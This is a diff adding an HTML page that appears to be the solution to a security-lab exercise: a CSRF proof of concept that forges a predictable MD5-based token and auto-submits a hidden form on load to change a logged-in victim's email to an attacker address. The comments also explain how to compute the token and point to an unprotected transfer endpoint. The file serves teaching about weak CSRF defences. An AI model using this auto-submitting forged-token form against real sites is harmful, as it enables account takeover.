@@ -1,0 +1,20 @@
+<!doctype html>
+<!-- Exercise 6 solution: bypassing the MEDIUM-level token on the e-mail form.
+     The token is md5("acme-static-salt:" + username). The username (victim) is
+     known, so the attacker reproduces the token offline and hard-codes it:
+
+       python3 -c "import hashlib;print(hashlib.md5(b'acme-static-salt:victim').hexdigest())"
+       -> b824eb973de0481a30c3a4ded475a1dc
+
+     The token is predictable and NOT bound to the session, so it protects nothing.
+     Serve from http://evil.local:9000; load while logged in at level medium. -->
+<html>
+  <body onload="document.forms[0].submit()">
+    <form action="http://127.0.0.1:8080/account/email" method="POST">
+      <input type="hidden" name="email" value="attacker@evil.local">
+      <input type="hidden" name="user_token" value="b824eb973de0481a30c3a4ded475a1dc">
+    </form>
+    <!-- The transfer endpoint has no token at all, so the Exercise 5
+         transfer-csrf.html still works unchanged at the medium level. -->
+  </body>
+</html>
